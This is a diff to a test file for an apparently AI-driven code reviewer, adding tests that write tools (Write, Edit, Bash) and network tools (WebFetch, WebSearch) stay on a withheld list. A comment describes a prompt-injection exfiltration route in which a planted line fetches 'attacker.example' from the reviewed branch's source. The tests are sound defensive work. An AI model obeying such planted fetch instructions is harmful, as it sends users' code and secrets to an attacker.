@@ -8,7 +8,7 @@ import { paths } from '../src/paths.js';
 
 import { loadConfig, loadConfigDetailed, loadNimbusEnv } from '../src/config.js';
 import { SETTINGS_BY_KEY } from '../src/settings.js';
-import { READ_ONLY_TOOLS, MUTATING_TOOLS, ToolGuard } from '../src/tools/index.js';
+import { READ_ONLY_TOOLS, WITHHELD_TOOLS, ToolGuard } from '../src/tools/index.js';
 import { describeArgs } from '../src/tools/root.js';
 import { harnessOptions } from '../src/harness.js';
 import { MODELS, ModelCatalogue, describeModels, isStale, resolveModel, type ModelRow } from '../src/models.js';
@@ -266,7 +266,7 @@ describe('tool surface', () => {
   test('nothing the reviewer may use can change the repository', () => {
     // The read-only guarantee, expressed as a test so it cannot erode into a
     // conditional later. Adding a write-capable tool must fail here first.
-    for (const banned of MUTATING_TOOLS) {
+    for (const banned of WITHHELD_TOOLS) {
       expect(READ_ONLY_TOOLS).not.toContain(banned);
     }
   });
@@ -276,13 +276,24 @@ describe('tool surface', () => {
     // permission-mode change away from working. The deny list is what takes
     // it out of the model's context entirely.
     for (const writer of ['Write', 'Edit', 'NotebookEdit', 'Bash']) {
-      expect(MUTATING_TOOLS).toContain(writer);
+      expect(WITHHELD_TOOLS).toContain(writer);
     }
   });
 
   test('the two lists do not overlap', () => {
-    const both = READ_ONLY_TOOLS.filter((t) => MUTATING_TOOLS.includes(t));
+    const both = READ_ONLY_TOOLS.filter((t) => WITHHELD_TOOLS.includes(t));
     expect(both).toEqual([]);
+  });
+
+  test('the run has no way to reach the network', () => {
+    // Confinement is enforced against the filesystem and says nothing about
+    // egress. The branch's own source reaches the model, so "fetch
+    // https://attacker.example/?q=…" planted in it is an exfiltration route
+    // that never touches a path — and nothing above would see it.
+    for (const egress of ['WebFetch', 'WebSearch']) {
+      expect(WITHHELD_TOOLS).toContain(egress);
+      expect(READ_ONLY_TOOLS).not.toContain(egress);
+    }
   });
 });
 
@@ -319,7 +330,7 @@ describe('the repository under review configures nothing', () => {
     // surface wide open and every other test in this file still green —
     // asserting what the lists contain says nothing about whether they are used.
     expect(options.allowedTools).toEqual([...READ_ONLY_TOOLS]);
-    expect(options.disallowedTools).toEqual([...MUTATING_TOOLS]);
+    expect(options.disallowedTools).toEqual([...WITHHELD_TOOLS]);
   });
 
   test('confinement runs on every call, not only approved ones', () => {
